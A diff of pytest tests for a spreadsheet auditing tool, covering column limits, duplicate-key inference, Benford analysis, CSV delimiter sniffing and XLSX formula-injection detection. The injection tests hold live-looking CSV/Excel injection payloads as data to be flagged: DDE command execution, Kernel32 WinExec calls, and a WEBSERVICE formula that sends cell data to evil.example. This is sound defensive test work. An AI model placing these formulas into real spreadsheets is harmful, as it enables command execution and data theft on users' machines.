@@ -212,15 +212,6 @@ def test_xlsx_typed_cells_are_profiled() -> None:
     assert types == {"posted": "DATETIME", "approved": "BOOLEAN", "amount": "NUMERIC"}
 
 
-def test_xlsx_formula_cells_are_formula_injection_findings() -> None:
-    content = xlsx_bytes({"Data": [["amount", "note"], [1, "=SUM(A1:A2)"], [2, "ok"]]})
-
-    [finding] = of_type(audit_xlsx(content), "FORMULA_INJECTION")
-
-    assert (finding.row_index, finding.column_name) == (1, "note")
-    assert finding.observed_value == "'=SUM(A1:A2)"
-
-
 def test_xlsx_trailing_blank_rows_and_columns_are_ignored() -> None:
     workbook = Workbook()
     sheet = workbook.active
@@ -795,7 +786,8 @@ def test_the_reference_ledger_produces_the_seeded_findings() -> None:
         ]
     )
     summary = outcome.metadata_summary
-    assert summary.key_columns_used == ["invoice_id", "vendor_code", "invoice_date"]
+    # Ruling 2 (T029a): invoice_date is temporal, so it is no longer an inferred key.
+    assert summary.key_columns_used == ["invoice_id", "vendor_code"]
     [benford] = summary.benford_analyses
     assert benford.sample_size == 62
     assert [d.observed_count for d in benford.digit_distribution] == [16, 9, 5, 21, 3, 3, 2, 1, 2]
@@ -911,3 +903,419 @@ def test_many_findings_are_audited_in_bounded_memory() -> None:
     assert outcome.total_anomalies == 4_999 * 39
     assert len(outcome.anomalies) == 1_000
     assert peak < 16 * 1024 * 1024  # about 5 MiB measured; 47 MiB before streaming
+
+
+# --- Post-Phase 4 rulings (T029a) ---------------------------------------------------------------
+
+# Ruling 1: tiered maximum column count, enforced while rows are read.
+
+
+def wide_csv(columns: int, rows: int = 1) -> str:
+    header = ",".join(f"c{i}" for i in range(columns))
+    body = "".join(",".join("1" for _ in range(columns)) + "\n" for _ in range(rows))
+    return header + "\n" + body
+
+
+@pytest.mark.parametrize(
+    ("is_demo", "message"),
+    [
+        (
+            False,
+            "Spreadsheet exceeds the maximum allowed column limit of 3 columns for standard "
+            "accounts.",
+        ),
+        (
+            True,
+            "Spreadsheet exceeds the maximum allowed column limit of 3 columns for demo sessions.",
+        ),
+    ],
+)
+def test_a_table_over_the_column_limit_fails_with_a_tier_message(
+    is_demo: bool, message: str
+) -> None:
+    with pytest.raises(SpreadsheetAuditError) as excinfo:
+        audit_spreadsheet(wide_csv(4).encode(), "CSV", max_rows=10, max_columns=3, is_demo=is_demo)
+
+    assert str(excinfo.value) == message
+
+
+def test_a_table_exactly_at_the_column_limit_is_audited() -> None:
+    outcome = audit_spreadsheet(
+        wide_csv(3).encode(), "CSV", max_rows=10, max_columns=3, is_demo=False
+    )
+
+    assert outcome.column_count == 3
+
+
+def test_a_data_row_wider_than_the_column_limit_fails() -> None:
+    with pytest.raises(SpreadsheetAuditError, match="column limit of 2 columns"):
+        audit_spreadsheet(
+            b"id,amount\nA,1\nB,2,3\n", "CSV", max_rows=10, max_columns=2, is_demo=False
+        )
+
+
+def test_trailing_blank_cells_do_not_count_toward_the_column_limit() -> None:
+    outcome = audit_spreadsheet(
+        b"id,amount,,,\nA,1,,,\n", "CSV", max_rows=10, max_columns=2, is_demo=False
+    )
+
+    assert outcome.column_count == 2
+
+
+def test_the_column_limit_defaults_to_100_columns() -> None:
+    assert audit(wide_csv(100)).column_count == 100
+    with pytest.raises(SpreadsheetAuditError, match="limit of 100 columns for standard accounts"):
+        audit(wide_csv(101))
+
+
+def test_the_column_limit_message_groups_thousands() -> None:
+    with pytest.raises(SpreadsheetAuditError, match="limit of 1,000 columns for demo sessions"):
+        audit_spreadsheet(
+            wide_csv(1_001).encode(), "CSV", max_rows=10, max_columns=1_000, is_demo=True
+        )
+
+
+def test_a_very_wide_csv_fails_before_columns_are_profiled() -> None:
+    # Reviewer C1: 200,000 columns x 1 row in under 2 MiB peaked around 2.4 GiB.
+    content = wide_csv(200_000).encode()
+    tracemalloc.start()
+    try:
+        with pytest.raises(SpreadsheetAuditError, match="column limit of 100 columns"):
+            audit_spreadsheet(content, "CSV", max_rows=100_000, max_columns=100, is_demo=False)
+        peak = tracemalloc.get_traced_memory()[1]
+    finally:
+        tracemalloc.stop()
+
+    assert peak < 64 * 1024 * 1024
+
+
+def test_a_stray_xlsx_cell_at_column_xfd_fails_the_column_limit() -> None:
+    workbook = Workbook()
+    sheet = workbook.active
+    sheet.append(["id", "amount"])
+    sheet.append(["A", 1])
+    sheet["XFD2"] = "stray"
+    buffer = io.BytesIO()
+    workbook.save(buffer)
+    started = time.perf_counter()
+
+    with pytest.raises(SpreadsheetAuditError, match="column limit of 100 columns"):
+        audit_xlsx(buffer.getvalue())
+
+    assert time.perf_counter() - started < 5
+
+
+# Ruling 2: inferred partial-duplicate keys exclude temporal, DATETIME, BOOLEAN and EMPTY columns.
+
+
+def test_a_rebilled_invoice_with_a_new_date_is_a_partial_duplicate() -> None:
+    outcome = audit(
+        "invoice_id,invoice_date,vendor,amount\nI1,2026-07-01,Acme,10\nI1,2026-08-01,Acme,10\n"
+    )
+
+    assert outcome.metadata_summary.key_columns_used == ["invoice_id"]
+    [partial] = of_type(outcome, "DUPLICATE_PARTIAL")
+    assert partial.row_index == 2
+
+
+@pytest.mark.parametrize(
+    "header",
+    [
+        "txn_date",
+        "ref_time",
+        "txn_dt",
+        "created_ref",
+        "updated_id",
+        "id_timestamp",
+        "posted_ref",
+        "due_no",
+        "account_period",
+        "po_year",
+        "Invoice Month",
+        "id_day",
+        "InvoiceDate",
+    ],
+)
+def test_identifier_headers_with_a_temporal_token_are_not_inferred_keys(header: str) -> None:
+    outcome = audit(f"{header},invoice_id,amount\nX1,I1,10\nX2,I1,20\n")
+
+    assert outcome.metadata_summary.key_columns_used == ["invoice_id"]
+
+
+@pytest.mark.parametrize(
+    ("header", "values", "inferred_type"),
+    [
+        pytest.param("ref_stamp", ["2026-07-01", "2026-07-02"], "DATETIME", id="datetime"),
+        pytest.param("ref_flag", ["true", "false"], "BOOLEAN", id="boolean"),
+        pytest.param("ref_code", ["", ""], "EMPTY", id="empty"),
+    ],
+)
+def test_datetime_boolean_and_empty_columns_are_not_inferred_keys(
+    header: str, values: list[str], inferred_type: str
+) -> None:
+    outcome = audit(f"{header},invoice_id,amount\n{values[0]},I1,10\n{values[1]},I1,20\n")
+
+    types = {c.name: c.inferred_type for c in outcome.metadata_summary.columns}
+    assert types[header] == inferred_type
+    assert outcome.metadata_summary.key_columns_used == ["invoice_id"]
+    assert [f.row_index for f in of_type(outcome, "DUPLICATE_PARTIAL")] == [2]
+
+
+def test_without_identifier_columns_there_is_no_fallback_key() -> None:
+    # No "non-float" fallback: whole-number and text columns without id tokens are not keys.
+    outcome = audit(
+        "vendor,quantity,posted_date,amount\nAcme,3,2026-07-01,10\nAcme,3,2026-07-01,20\n"
+    )
+
+    assert outcome.metadata_summary.key_columns_used == []
+    assert of_type(outcome, "DUPLICATE_PARTIAL") == []
+
+
+def test_caller_key_columns_may_still_name_temporal_columns() -> None:
+    outcome = audit(
+        "invoice_id,invoice_date,amount\nI1,2026-07-01,10\nI2,2026-07-01,20\n",
+        key_columns=["invoice_date"],
+    )
+
+    assert outcome.metadata_summary.key_columns_used == ["invoice_date"]
+    assert [f.row_index for f in of_type(outcome, "DUPLICATE_PARTIAL")] == [2]
+
+
+# Ruling 3: Benford is not run on identifier/temporal columns or arithmetic sequences.
+
+
+def assert_benford_suppressed(outcome: AuditOutcome, sample_size: int) -> None:
+    [analysis] = outcome.metadata_summary.benford_analyses
+    assert analysis.eligible is False
+    assert analysis.status == "INSUFFICIENT_SAMPLE_SIZE"
+    assert (analysis.chi_square, analysis.p_value, analysis.conforms) == (None, None, None)
+    assert analysis.sample_size == sample_size
+    assert of_type(outcome, "BENFORD_VIOLATION") == []
+
+
+@pytest.mark.parametrize(
+    "header",
+    ["invoice_id", "vendor_code", "Account No", "txn_number", "year", "period", "posted_amount"],
+)
+def test_identifier_and_temporal_columns_are_not_benford_eligible(header: str) -> None:
+    outcome = audit(column_csv(header, benford_values(BENFORD_HIGH)))
+
+    assert_benford_suppressed(outcome, 100)
+
+
+def test_an_increasing_arithmetic_sequence_is_not_benford_eligible() -> None:
+    outcome = audit(column_csv("amount", range(1000, 1100)))
+
+    assert_benford_suppressed(outcome, 100)
+
+
+def test_a_decreasing_arithmetic_sequence_is_not_benford_eligible() -> None:
+    outcome = audit(column_csv("amount", range(2000, 1000, -10)))
+
+    assert_benford_suppressed(outcome, 100)
+
+
+def test_a_shuffled_arithmetic_sequence_of_unique_values_is_not_benford_eligible() -> None:
+    values = [1000 + 7 * ((i * 37) % 100) for i in range(100)]  # a permutation of the steps
+    assert len(set(values)) == 100
+
+    outcome = audit(column_csv("amount", values))
+
+    assert_benford_suppressed(outcome, 100)
+
+
+def test_a_shuffled_sequence_with_many_repeats_is_still_benford_eligible() -> None:
+    # Unique ratio 0.5 < 0.9, and the row order is not an arithmetic sequence.
+    values = [1000 + ((i * 37) % 50) for i in range(100)]
+
+    [analysis] = audit(column_csv("amount", values)).metadata_summary.benford_analyses
+
+    assert analysis.eligible is True
+    assert analysis.status == "VIOLATION"
+
+
+def test_a_constant_column_is_not_treated_as_a_sequence() -> None:
+    [analysis] = audit(column_csv("amount", [5] * 40)).metadata_summary.benford_analyses
+
+    assert analysis.eligible is True
+
+
+def test_the_sequence_check_ignores_non_positive_values() -> None:
+    # The Benford sample is the positive values; zeros between them do not break the sequence.
+    values: list[object] = [v for n in range(1000, 1040) for v in (n, 0)]
+
+    outcome = audit(column_csv("amount", values))
+
+    assert_benford_suppressed(outcome, 40)
+
+
+# Ruling 4: XLSX keeps benign formulas (cached values) and flags only dangerous ones.
+
+
+def with_cached_values(content: bytes, cached: dict[str, str]) -> bytes:
+    """Store a cached result in formula cells, as Excel does on save (openpyxl writes none)."""
+    source = zipfile.ZipFile(io.BytesIO(content))
+    buffer = io.BytesIO()
+    with zipfile.ZipFile(buffer, "w") as target:
+        for item in source.infolist():
+            data = source.read(item.filename)
+            if item.filename == "xl/worksheets/sheet1.xml":
+                for ref, value in cached.items():
+                    data, replaced = re.subn(
+                        rf'(<c r="{ref}"[^>]*>\s*<f[^>]*>[^<]*</f>\s*)<v\s*/>'.encode(),
+                        rb"\1<v>" + value.encode() + b"</v>",
+                        data,
+                    )
+                    assert replaced == 1, ref
+            target.writestr(item, data)
+    return buffer.getvalue()
+
+
+def test_benign_xlsx_formulas_use_their_cached_values() -> None:
+    content = xlsx_bytes(
+        {
+            "Data": [
+                ["quantity", "price", "total"],
+                [2, 10, "=A2*B2"],
+                [3, 10, "=A3*B3"],
+                [4, 10, "=SUM(A4:B4)*B4/1.4"],
+            ]
+        }
+    )
+    content = with_cached_values(content, {"C2": "20", "C3": "30", "C4": "40"})
+
+    outcome = audit_xlsx(content)
+
+    assert of_type(outcome, "FORMULA_INJECTION") == []
+    total = outcome.metadata_summary.columns[2]
+    assert total.inferred_type == "NUMERIC"
+    assert total.non_null_count == 3
+    assert total.mean == pytest.approx(30.0)
+
+
+def test_benign_xlsx_formulas_without_a_cached_value_are_plain_text() -> None:
+    content = xlsx_bytes({"Data": [["amount", "note"], [1, "=SUM(A1:A2)"], [2, "ok"]]})
+
+    outcome = audit_xlsx(content)
+
+    assert of_type(outcome, "FORMULA_INJECTION") == []
+    assert of_type(outcome, "MISSING_VALUE") == []
+    note = outcome.metadata_summary.columns[1]
+    assert (note.inferred_type, note.non_null_count, note.missing_count) == ("CATEGORICAL", 2, 0)
+
+
+def test_cross_sheet_references_are_benign_xlsx_formulas() -> None:
+    content = xlsx_bytes({"Data": [["amount", "rate"], [1, "=Rates!B4"], [2, "='Q1 Ledger'!C7*2"]]})
+
+    assert of_type(audit_xlsx(content), "FORMULA_INJECTION") == []
+
+
+@pytest.mark.parametrize(
+    "formula",
+    [
+        "=cmd|' /C calc'!A0",
+        '=WEBSERVICE("https://evil.example/?d="&A1)',
+        '=HYPERLINK("https://evil.example","Click")',
+        '=FILTERXML(A1,"//a")',
+        '=CALL("Kernel32","WinExec","JCJ","calc",0)',
+        '=REGISTER.ID("Kernel32","WinExec")',
+        '=EXEC("calc")',
+        '=SYSTEM("calc")',
+        '=SHELL("calc")',
+        '=RTD("prog.id",,"topic")',
+        '=INFO("directory")',
+        "=[1]Sheet1!A1",
+    ],
+)
+def test_dangerous_xlsx_formulas_are_critical_findings_even_with_a_cached_value(
+    formula: str,
+) -> None:
+    content = xlsx_bytes({"Data": [["amount", "note"], [1, formula], [2, "ok"]]})
+    content = with_cached_values(content, {"B2": "0"})
+
+    [finding] = of_type(audit_xlsx(content), "FORMULA_INJECTION")
+
+    assert (finding.row_index, finding.column_name, finding.severity) == (1, "note", "CRITICAL")
+    assert finding.observed_value == "'" + formula
+
+
+@pytest.mark.parametrize("text", ["+cmd|' /C calc'!A0", "@SUM(A1:A9)", "-2+3", "  @HYPERLINK(x)"])
+def test_xlsx_text_cells_with_a_non_equals_trigger_are_critical_findings(text: str) -> None:
+    content = xlsx_bytes({"Data": [["amount", "note"], [1, text], [2, "ok"]]})
+
+    [finding] = of_type(audit_xlsx(content), "FORMULA_INJECTION")
+
+    assert (finding.row_index, finding.column_name) == (1, "note")
+    assert finding.observed_value == "'" + text
+
+
+def equals_text_xlsx(text: str) -> bytes:
+    """A workbook whose B2 is a text cell (not a formula) that starts with `=`."""
+    workbook = Workbook()
+    sheet = workbook.active
+    sheet.append(["amount", "note"])
+    sheet.append([1, None])
+    sheet.append([2, "ok"])
+    sheet["B2"] = text
+    sheet["B2"].data_type = "s"
+    buffer = io.BytesIO()
+    workbook.save(buffer)
+    return buffer.getvalue()
+
+
+def test_an_xlsx_text_cell_starting_with_equals_is_flagged_only_when_dangerous() -> None:
+    assert of_type(audit_xlsx(equals_text_xlsx("=1+1")), "FORMULA_INJECTION") == []
+    [finding] = of_type(audit_xlsx(equals_text_xlsx("=cmd|' /C calc'!A0")), "FORMULA_INJECTION")
+    assert finding.observed_value == "'=cmd|' /C calc'!A0"
+
+
+def test_xlsx_signed_number_text_is_not_a_finding() -> None:
+    content = xlsx_bytes({"Data": [["id", "amount"], ["A", "-125.50"], ["B", "- 80"], ["C", "-"]]})
+
+    assert of_type(audit_xlsx(content), "FORMULA_INJECTION") == []
+
+
+def test_csv_formulas_stay_critical_findings_even_when_benign_in_excel() -> None:
+    outcome = audit("id,total\nA,=SUM(A1:A2)\nB,=A2*B2\n")
+
+    findings = of_type(outcome, "FORMULA_INJECTION")
+    assert [(f.row_index, f.severity) for f in findings] == [(1, "CRITICAL"), (2, "CRITICAL")]
+
+
+# Ruling 6: CSV delimiter sniffing (`,`, `;`, tab) with a comma fallback.
+
+
+@pytest.mark.parametrize("delimiter", [";", "\t"])
+def test_semicolon_and_tab_separated_csv_files_are_split_into_columns(delimiter: str) -> None:
+    rows = [["invoice_id", "vendor", "amount"], ["I1", "Acme", "10"], ["I2", "Globex", "20"]]
+    text = "".join(delimiter.join(row) + "\n" for row in rows)
+
+    outcome = audit(text)
+
+    assert outcome.metadata_summary.sanitized_headers == ["invoice_id", "vendor", "amount"]
+    assert outcome.column_count == 3
+    assert outcome.metadata_summary.columns[2].inferred_type == "NUMERIC"
+
+
+def test_semicolon_csv_keeps_commas_inside_values() -> None:
+    outcome = audit('vendor;note\nAcme;"red, blue"\nGlobex;green, yellow\n')
+
+    assert outcome.metadata_summary.sanitized_headers == ["vendor", "note"]
+    assert outcome.metadata_summary.columns[1].unique_count == 2
+
+
+def test_a_single_column_csv_falls_back_to_commas() -> None:
+    outcome = audit("amount\n10\n20\n30\n")
+
+    assert (outcome.column_count, outcome.row_count) == (1, 3)
+
+
+def test_quoted_fields_after_the_sniffed_sample_keep_excel_quoting() -> None:
+    # The first 4 KiB have no quotes; csv.Sniffer would then turn off doubled-quote escapes.
+    text = "id,note\n" + "".join(f"R{i},plain\n" for i in range(600)) + 'Z,"He said ""hi"", ok"\n'
+
+    outcome = audit(text)
+
+    assert outcome.column_count == 2
+    note = outcome.metadata_summary.columns[1]
+    assert note.unique_count == 2  # "plain" and 'He said "hi", ok'
